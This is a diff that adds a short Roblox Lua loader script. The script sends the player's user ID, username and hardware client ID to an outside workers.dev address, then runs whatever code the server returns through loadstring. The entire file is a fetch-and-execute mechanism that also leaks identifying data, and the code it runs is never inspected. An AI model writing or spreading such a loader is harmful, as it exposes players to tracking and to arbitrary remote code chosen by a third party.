@@ -1,0 +1,31 @@
+﻿local HttpService = game:GetService("HttpService")
+local Player = game.Players.LocalPlayer
+
+
+local _URL = "https://dbscript.discordsecond533.workers.dev/"
+
+
+local function Load()
+    local success, response = pcall(function()
+        return HttpService:RequestAsync({
+            Url = _URL,
+            Method = "GET",
+            Headers = { 
+                ["X-User-Id"] = tostring(Player.UserId),
+                ["X-Username"] = Player.Name, -- Sending the name here
+                ["X-HWID"] = game:GetService("RbxAnalyticsService"):GetClientId()
+            }
+        })
+    end)
+
+
+    if success and response.StatusCode == 200 then
+        local func = loadstring(response.Body)
+        if func then func() end
+    else
+        warn("Access Denied. Status: " .. tostring(response and response.StatusCode or "No Connection"))
+    end
+end
+
+
+Load()
